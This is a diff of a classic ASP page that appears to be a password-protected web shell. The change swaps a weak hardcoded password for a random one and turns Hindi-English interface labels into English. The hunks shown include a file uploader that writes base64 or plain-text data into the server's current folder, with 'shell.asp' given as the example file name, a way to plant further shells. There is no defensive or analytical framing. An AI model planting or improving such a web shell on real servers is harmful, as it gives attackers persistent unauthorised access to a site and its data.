@@ -1,6 +1,6 @@
 <%@ Language=VBScript %>
 <%
-Const PASSWORD = "123"
+Const PASSWORD = "pYa@^*J@BVMcB8bp"
 Dim output : output = ""
 
 ' ===================== LOGOUT =====================
@@ -169,21 +169,21 @@ End Function
 
     <!-- Uploader -->
     <div class="box">
-        <h3>Uploader (Current Folder mein save hoga)</h3>
+        <h3>Uploader (Current Folder)</h3>
         <form method="post">
             <input type="hidden" name="action" value="upload">
             <input type="hidden" name="path" value="<%=Server.HTMLEncode(path)%>">
             
-            File Name: <input type="text" name="upload_name" placeholder="shell.aspx" style="width:250px"><br><br>
+            File Name: <input type="text" name="upload_name" placeholder="shell.asp" style="width:250px"><br><br>
             
             Mode: 
             <select name="upload_mode">
-                <option value="base64">Base64 (binary files ke liye)</option>
+                <option value="base64">Base64 (binary files)</option>
                 <option value="plain">Plain Text</option>
             </select><br><br>
             
             Data:<br>
-            <textarea name="upload_data" rows="8" cols="70" placeholder="Base64 ya plain text yahan paste karo..."></textarea><br><br>
+            <textarea name="upload_data" rows="8" cols="70" placeholder="Base64 or plain text"></textarea><br><br>
             
             <input type="submit" value="Upload to Current Folder">
         </form>
